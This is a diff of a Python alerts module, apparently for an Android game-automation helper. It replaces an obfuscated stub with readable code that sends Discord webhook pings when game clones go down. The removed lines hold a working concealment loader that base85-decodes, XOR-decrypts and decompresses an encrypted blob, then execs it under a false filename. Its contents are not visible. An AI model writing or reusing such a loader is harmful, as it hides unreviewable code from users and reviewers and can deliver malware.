@@ -1,12 +1,105 @@
-# bss-android public build
-import base64 as _b, hashlib as _h, zlib as _z
-def _l(_p, _k):
-    _d, _key = _b.b85decode(_p), _b.b85decode(_k)
-    _o, _s, _i = bytearray(len(_d)), _h.sha256(_key).digest(), 0
-    while _i < len(_d):
-        for _j, _v in enumerate(_d[_i:_i + 32]):
-            _o[_i + _j] = _v ^ _s[_j]
-        _s = _h.sha256(_s + _key).digest()
-        _i += 32
-    return _z.decompress(_o).decode('utf-8')
-exec(compile(_l('GJSqx1n!)=pREZVy!?mC9N;XR6t+wda~(_Dn^}9+*QE}q^$K?bP0ysBdUo;-c0-;|v0Y=WrAq}qA`Ft68t0#lPn7A#QSQ}AV-hPWWmaMMjDr9j1X%-!&+IDhu_vA@Hw2_rj&#QW5O3O#9-1`7hBQNNg$?^nCnK&l_M%<k7blMv>B5u$q@|$QtkmXV5LVLc4z;Bb2&a~j%?!EIE|R#pNP#!f*|sw2F+|XxhX9w@vh`97CIZqRAs+^@XVvN&fS1VN_>3b%F<|hcJCNmkeqIZblSNtV?J-+LT7#QzyAt5!IX%>I)^Eci`$vRCQ6|*G4=#=*CzyHEdF*|gKet^*Y%qp=JU@BhN7<or!?Mqq+R2t>Q+ZcmSKB?#8%GaC5{9JO6*cB5gsZbjSCIFzX)F&i@!OXz{iHvfV5i;?WPf+x>a|09ntwYGX~(R%t+?HMYRu2|@nskdIKJonHi7>`Gs9_wZ>HEjG5ZC|K46>^GkDjE-CNW|9j3K$b`^fIdf|c7cGoCx80J}CpU~AxWNaSd@V}|EUg+>yp$*sT4Jyb~h_sx|1$-wK?JwidAM1ySH>Wqu(~ObD@h<5`rBj#u>(*k+74dIYW~^WZ7_uPnEp|Ky<AQ%1Ct=W6PB~9j3#P)>Y5b_k-u!TCm3Sdq^qmczp9Y^6rXJ><)jdIYVC=gYw%5?M{~GbxRotYLWXn@2nOOn~<SMRE)E4OnezC}3g+AW+ZvOrV=IdS!zk+G)!71H<75I9WAge7MSC)u@u=U)cD|*<7nB?glBY6+rzoA<neoe{?yZewO=jq%EjYAm}D}u(@4m4*|8bF&{Dhh>u-`n*UJk7pe<Vt83i~liMV!$n_Y~b+J>G2RL$$!mu+|0maPNFZ_P+ZT8fq^aSL_uNUSlKPB(_?T(CQq^Pzx{|ywE8-IlGsV<;#Ere;Z66oc}Ho|{pzfiC8m#-6q9&~Gw>T~v1*y>pQ=gCMKD}rLuI3}Fr9EZiI8y9f==ck%TxcbS}`laJ*^}o+m1|2JQ;@n%crw2cZGqbA?$FI3IE^(cn;P^J9=^ba4}7!fBkZry2@p-kaAry{qs~LuNr~(gal$b7Is|Td=4%PogE6aJokdl<dIjcEnXqF=rofAy0V%W)1C;Ys05nCeVSSOrX;>#%81uQE_1kt1=bTReL<bP;B7K17Vw!Yr4TH$snd>Gb2PB5X7?cvfp+ZW2O%WdV0WOX(`%bBdv3&EbM3@$^e?Z=S~%FUG9_%as4?n^*Tal9gk50nh<wnUst?M999)p5LdzcZo|j|m>uN*(shyuDUjc}AD<h{Na<T9?(QN(phTbTdx1-`3PO6o}m3BNyNCW_^8YWSWa~r`bz#Zd$4|y*u%_W^ABq3Jtv4VT0QF@^U1KskT($J^3$>7KED7gD|`h3Tf{%A9PXMMD8?Kc6j|Jv0G9cJFmsNnw~3KbgD^!*X65mf&Mvyh@S)%2-21;EEIf}drCa$%1rgB_rP@+A#98qu&@I-6Iiq2q&7IQwHx20UlFH&jaUKv%_E|2`LGF|0?awMK4=1nJGopHld4XumjE98K~9vDcn;`t|w-rq|DQm*0-5<#shHw}<A|okT&JWs!HIuu-hM9F<PRpQ}KM592W?8DH8@j_We5c^9*BuI?eim2Z_z-=l}qm8PN4<!;d`{A=-psx<b^oEc~rBI{<-c;_EZt+m&^R!*nlp>$M6AqFX~&7pgY!<x%?u#?8t!Q0n|9822&c=H(VZ6B7`Fkmmm*TeWoNMk{<_Af4GVQ{_bJeWuUfXs+tGd%Fwrg{BvKoH{K{D1uW^WxI=Ozk>e>>wI9FyN!p{(<ZRt3CM<@+1#0M0&=zm#_IpVE{KzAgsLGaUka9Pt0B^{BAq`z0mJff&Zqe=@&lt<QAkBt;I_HgEffVP}`_gi{C#qC=upbP{8xX*>c*m-4>?_R5F)z6(=oq9vR(6CVPPz6cOoRa!0Ziq+!!}ksngCh;fNuxD;#!<pO17086OJY>#^QLOey96pa5S5Q4xbrwUF?vBChKM2lviL8U%BHeG~x^nDbe{hL$`InhFen67Uq((IsZ{ylX#zad{9*C0*+O=+-LpJ6pvv45s%aRv5L+DjhA6HPeL%gYX|KdO3!FD|16poCPeSDbWU;i!={7)!f~+@<)zK<`$EJ?k0PtrTsAgye8a`_y|OaNHghnLZ9B0@Q1*FhJ-|t%ZEw_=5XuwU%=Ptp$L?m}GZ81CfUa#-QPR_eg0m4#PI~u{WT!+=G0ouXv%WZXZ-J#6n?RXI5J3o)f(>&b&jy5Db_i!Jyc9K;Hr9Fuc~k+^t@okGZCjv)hzZF#', 'dhrn~OeMB&-))o_QV^BwHL|D?|Nf_D'), globals().get('__file__', '<bss_android/alerts.py>'), 'exec'), globals())
+import json
+import os
+import re
+import threading
+import time
+import urllib.error
+import urllib.request
+from .common import DATA_DIR, FAR, write_private
+ALERTS_PATH = os.path.join(DATA_DIR, 'alerts.json')
+WEBHOOK_RE = re.compile('https://(?:ptb\\.|canary\\.)?discord(?:app)?\\.com/api/(?:v\\d+/)?webhooks/\\d{5,25}/[\\w-]{20,120}', re.ASCII)
+USER_RE = re.compile('\\d{15,21}', re.ASCII)
+
+def post_discord(url: str, body: dict):
+    req = urllib.request.Request(url, json.dumps(body).encode(), {'Content-Type': 'application/json', 'User-Agent': 'bss-android'})
+    urllib.request.urlopen(req, timeout=8).close()
+
+def ago(seconds: float) -> str:
+    m = int(seconds // 60)
+    return f'{m} min' if m < 60 else f'{m // 60} h {m % 60} min'
+
+class Alerts:
+    GRACE = 120
+    EVERY = 300
+    RETRY = 60
+
+    def __init__(self, path: str=ALERTS_PATH, post=post_discord, clock=time.time, stopwatch=time.monotonic):
+        self.path, self.post, self.clock, self.stopwatch = (path, post, clock, stopwatch)
+        self.lock = threading.Lock()
+        self.since: dict[str, float] = {}
+        self.next = 0.0
+        self.told = False
+        self.late: list[str] = []
+        self.last: float | None = None
+        self.error: str | None = None
+        try:
+            with open(path, 'r', encoding='utf-8') as f:
+                kept = json.load(f)
+        except (OSError, ValueError):
+            kept = {}
+        self.webhook = str(kept.get('webhook') or '')
+        self.user = str(kept.get('user') or '')
+        self.on = kept.get('on') is True
+
+    def info(self) -> dict:
+        with self.lock:
+            return {'ok': True, 'on': self.on, 'user': self.user, 'has_webhook': bool(self.webhook), 'last': self.last, 'error_text': self.error}
+
+    def save(self, data: dict) -> dict:
+        with self.lock:
+            webhook, user = (self.webhook, self.user)
+            if isinstance(data.get('webhook'), str):
+                webhook = data['webhook'].strip()
+                if webhook and (not WEBHOOK_RE.fullmatch(webhook)):
+                    return {'ok': False, 'error': "that isn't a discord webhook link"}
+            if data.get('user') is not None:
+                user = str(data['user']).strip()
+                if user and (not USER_RE.fullmatch(user)):
+                    return {'ok': False, 'error': 'the user id is the long number discord copies, not the name'}
+            on = data['on'] is True if 'on' in data else self.on
+            if on and (not (webhook and user)):
+                return {'ok': False, 'error': 'it needs a webhook and a user id first'}
+            write_private(self.path, json.dumps({'webhook': webhook, 'user': user, 'on': on}))
+            self.webhook, self.user, self.on, self.error = (webhook, user, on, None)
+        return self.info()
+
+    def _send(self, text: str, ping: bool) -> str | None:
+        with self.lock:
+            url, user = (self.webhook, self.user)
+        if not url or not user:
+            return 'it needs a webhook and a user id first'
+        try:
+            self.post(url, {'content': (f'<@{user}> ' if ping else '') + text[:1500], 'allowed_mentions': {'users': [user] if ping else [], 'parse': []}})
+            err = None
+            self.last = self.clock()
+        except urllib.error.HTTPError as e:
+            err = "discord says that webhook doesn't exist any more" if e.code in (401, 403, 404) else f'discord answered {e.code}'
+        except Exception as e:
+            err = f"couldn't reach discord ({type(e).__name__})"
+        self.error = err
+        return err
+
+    def test(self) -> dict:
+        err = self._send(f"test ping from {('the helper. this is how it looks when a game' if FAR else 'the phone. this is how it looks when a clone')} is down.", True)
+        return {'ok': False, 'error': err} if err else {'ok': True}
+
+    def tell(self, text: str):
+        if self.on:
+            self._send(text, True)
+
+    def tick(self, down: dict[str, str]):
+        now = self.stopwatch()
+        self.since = {name: self.since.get(name, now) for name in down}
+        if not self.on:
+            self.told = False
+            return
+        late = [n for n in down if now - self.since[n] >= self.GRACE]
+        if late:
+            self.late = late
+            if now >= self.next:
+                err = self._send('\n'.join((f'**{n}** is down: {down[n]} ({ago(now - self.since[n])})' for n in late)), True)
+                self.next = now + (self.RETRY if err else self.EVERY)
+                self.told = self.told or not err
+        elif self.told and (not down):
+            self.told = bool(self._send(f"{' and '.join(self.late)} plays again." if FAR else 'all clones are playing again.', False))
+            self.next = 0.0
